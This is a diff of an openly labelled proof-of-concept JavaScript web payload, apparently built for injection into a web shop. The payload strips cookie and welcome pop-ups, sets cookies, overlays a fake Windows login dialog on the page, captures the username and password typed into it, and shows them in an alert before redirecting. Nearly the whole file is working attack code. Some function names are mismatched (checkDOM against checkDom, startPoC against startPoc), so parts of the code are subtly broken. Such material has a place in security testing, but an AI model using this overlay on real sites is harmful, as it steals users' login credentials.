@@ -1,5 +1,117 @@
-let runOnce = false;
-const phishHtml = `
+function displayLogMsg(inputLogMsg) {
+  function formatTime(inputTimeDigit, inputTotalDigits) {
+    return String(inputTimeDigit).padStart(inputTotalDigits, 0);
+  }
+  let currentTime = new Date();
+  let currentTimeHr = formatTime(currentTime.getHours(), 2);
+  let currentTimeMin = formatTime(currentTime.getMinutes(), 2);
+  let currentTimeSec = formatTime(currentTime.getSeconds(), 2);
+  let currentTimeMsec = formatTime(currentTime.getMilliseconds(), 3);
+  console.log('[' + `${currentTimeHr}:${currentTimeMin}:${currentTimeSec}.${currentTimeMsec}` + '] ' + inputLogMsg);
+}
+// STEP 1 - REMOVE UNREQUIRED HTML ELEMENTS FROM DOM (E.G. COOKIE CONSENT POPUP)
+async function checkDom() {
+  // GET HTML ELEMENTS FROM PAGE TO REMOVE
+  //   OVERLAY BACKGROUND
+  const background = document.getElementsByClassName('cdk-overlay-container');
+  //   COOKIE CONSENT POPUP
+  const cookieConsentPopupDiv = document.getElementsByTagName('div');
+  const cookieConsentPopup = cookieConsentPopupDiv[0].getAttribute('aria-label');
+  // [CASE] ELEMENTS NOT PRESENT IN PAGE (WEB BROWSER DEPENDENT)
+  if ((background.length == 0) && (cookieConsentPopup == null)) {
+    displayLogMsg('NO DOM ELEMENTS TO REMOVE IN PAGE');
+    startPoC();
+  }
+  // [CASE] ELEMENTS PRESENT IN PAGE (WEB BROWSER DEPENDENT)
+  else {
+    // ATTEMPT TO REMOVE ELEMENT - BACKGROUND
+    if (background.length > 0) {
+      displayLogMsg('REMOVING DOM ELEMENT - BACKGROUND');
+      background[0].remove();
+      backgroundDeleted = true;
+    }
+    // ATTEMPT TO REMOVE ELEMENT - POPUP
+    if (cookieConsentPopup != null) {
+      displayLogMsg('REMOVING DOM ELEMENT - COOKIE CONSENT POPUP');
+      cookieConsentPopupDiv[0].remove();
+      cookieConsentPopupDeleted = true;
+    }
+    // CHECK STATUS
+    if ((!backgroundDeleted) || (!cookieConsentPopupDeleted)) {
+      displayLogMsg('DOM ELEMENTS NOT DELETED => REPEATING CHECK');
+      setTimeout(() => {
+        checkDOM();
+      }, 10);
+    } else {
+      displayLogMsg('DOM ELEMENTS DELETED');
+      startPoC();
+    }
+  }
+}
+// STEP 2 - PREPARE EXPLOITATION CONTEXT (E.G. (RE)CONFIGURE COOKIES)
+async function startPoc() {
+  displayLogMsg('STARTING POC');
+  // SET COOKIES
+  //   DISABLE FURTHER POPUPS - WELCOME BANNER
+  setCookie('welcomebanner_status', 'dismiss', '/', 1440, '');
+  displayLogMsg('WELCOME BANNER POPUPS DISABLED');
+  //   DISABLE FURTHER POPUPS - CONSENT COOKIE
+  setCookie('cookieconsent_status', 'dismiss', '/', 1440, '');
+  displayLogMsg('COOKIE CONSENT POPUPS DISABLED');
+  // [CASE] RUN (PAYLOAD) ONCE ENABLED AND COOKIE NOT SET => SET RUNONCE COOKIE AND EXECUTE PAYLOAD
+  if ((runOnce) && !(/^(.*;)?\s*winPhi\s*=\s*[^;]/.test(document.cookie))) {
+    setCookie('winPhi', 'true', '/', 525600, '');
+    displayLogMsg('RUNONCE COOKIE SET');
+    executePayload();
+  }
+  // [CASE] RUN (PAYLOAD) ONCE NOT ENABLED => EXECUTE PAYLOAD
+  if (!runOnce) {
+    executePayload();
+  }
+}
+function setCookie(inputCookieName, inputCookieValue, inputCookiePath, inputCookieExpiryMinutes, inputCookiePostfix) {
+  const cookieExpiry = new Date(+ new Date() + inputCookieExpiryMinutes * 60 * 1000);
+  document.cookie = inputCookieName + '=' + inputCookieValue + '; path=' + inputCookiePath + '; expires=' + cookieExpiry.toUTCString() + ';' + inputCookiePostfix;
+}
+// STEP 3 - EXECUTE PAYLOAD (HIGH-LEVEL OVERVIEW)
+async function executePayload() {
+  // PLACE WINDOWS LOGIN HTML ON TOP OF CURRENT PAGE
+  addHtmlToCurrPage();
+}
+function addHtmlToCurrPage() {
+  const phishDiv = document.createElement('div');
+  phishDiv.innerHTML = windowsPhishHtml;
+  document.getElementsByTagName('body')[0].appendChild(phishDiv);
+  displayLogMsg('ADDED WINDOWS PHISH LOGIN HTML');
+  // ADD EVENTLISTENER
+  //   MONITOR PRESSING OF ENTER KEY EVENT
+  document.getElementById('password').addEventListener('keyup', event => {
+    if(event.key !== 'Enter') {
+      return;
+    }
+    document.getElementById('okbutton').click();
+    event.preventDefault();
+  });
+  //   MONITOR CLICK EVENTS ON CANCEL AND OK BUTTONS
+  document.addEventListener("click", event => {
+    if ((event.target.id === "okbutton") || (event.target.id === "cancelbutton")) {
+      submitLoginForm();
+    }
+  });
+  displayLogMsg('ADDED EVENT LISTENERS');
+  // CHANGE ADDRESS BAR URI BY NAVIGATING TO DIFFERENT URI AND DISABLE BACK BUTTON
+  window.location.href = window.location.href.split('#')[0] + '#products';
+}
+async function submitLoginForm() {
+  const username = document.getElementById('username').value;
+  const password = document.getElementById('password').value;
+  const redirectUri = window.location.protocol + '//' + window.location.hostname + window.location.pathname;
+  displayLogMsg('PHISHED WINDOWS CREDENTIALS:\n   Username: ' + username + '\n   Password: ' + password);
+  alert('PHISHED WINDOWS CREDENTIALS:\n   Username: ' + username + '\n   Password: ' + password);
+  window.open(redirectUri, '_self');
+}
+// HARDCODED VALUES
+const windowsPhishHtml = `
 <style>
   .button73 {
     width: 190px;
@@ -70,66 +182,11 @@ const phishHtml = `
   </form>
 </div>
 `;
-async function submitLoginForm() {
-  let username = document.getElementById('username').value;
-  let password = document.getElementById('password').value;
-  let redirURL = window.location.protocol + '//' + window.location.hostname + window.location.pathname;
-  alert('PHISHED WINDOWS CREDENTIALS:\n   Username: ' + username + '\n   Password: ' + password);
-  window.open(redirURL, '_self');
-}
-document.addEventListener("click", function(e) {
-  if ((e.target.id === "okbutton") || (e.target.id === "cancelbutton")) {
-    submitLoginForm();
-  }
-});
-function execPayld() {
-  let phishDiv = document.createElement('div');
-  phishDiv.innerHTML = phishHtml;
-  document.getElementsByTagName('body')[0].appendChild(phishDiv);
-  document.getElementById('password').addEventListener('keyup', event => {
-    if(event.key !== 'Enter') return;
-    document.getElementById('okbutton').click();
-    event.preventDefault();
-  });
-  window.location.href = window.location.href.split('#')[0] + '#products';
-}
-function checkDOM() {
-  var popupElements1 = document.getElementsByClassName('cdk-overlay-container');
-  var popupElements2 = document.getElementsByTagName('div');
-  if (popupElements1.length > 0) {
-    console.log('[*] Removing popup DOM element #1 (welcome)');
-    popupElements1[0].remove();
-  }
-  if (popupElements2[0].getAttribute('aria-label') == 'cookieconsent') {
-    console.log('[*] Removing popup DOM element #2 (cookie consent)');
-    popupElements2[0].remove();
-    cookieConsentElementDeleted = true;
-  }
-  if ((popupElements1[0] != undefined) || (!cookieConsentElementDeleted)) {
-    console.log('[*] DOM popups NOT deleted');
-    setTimeout(() => { checkDOM(); }, 10);
-  } else {
-    console.log('[*] DOM popups deleted');
-    startPoC();
-  }
-}
-function startPoC() {
-  // [CASE] RUN (PAYLOAD) ONCE ENABLED AND COOKIE NOT SET => SET RUNONCE COOKIE AND EXECUTE PAYLOAD
-  if ((runOnce) && !(/^(.*;)?\s*winPhi\s*=\s*[^;]/.test(document.cookie))) {
-    let cookExp = new Date();
-    cookExp.setFullYear(cookExp.getFullYear() + 1);
-    let cook = 'winPhi=true; path=/; expires=' + cookExp.toUTCString();
-    document.cookie = cook;
-    execPayld();
-  }
-  // [CASE] RUN (PAYLOAD) ONCE NOT ENABLED => EXECUTE PAYLOAD
-  if (!runOnce) {
-    execPayld();
-  }
-}
-var cookieConsentElementDeleted = false;
-let cookExpiry = new Date(+ new Date() + 1440 * 60 * 1000);
-document.cookie = 'welcomebanner_status=dismiss; path=/; domain=' + window.document.domain + '; expires=' + cookExpiry.toUTCString() + ';';
-document.cookie = 'cookieconsent_status=dismiss; path=/; domain=' + window.document.domain + '; expires=' + cookExpiry.toUTCString() + ';';
-checkDOM();
+const runOnce = true;
+let backgroundDeleted = false;
+let cookieConsentPopupDeleted = false;
+// START
+checkDom()
+  .then(result => startPoc())
+  .then(result => executePayload());
 // EoF
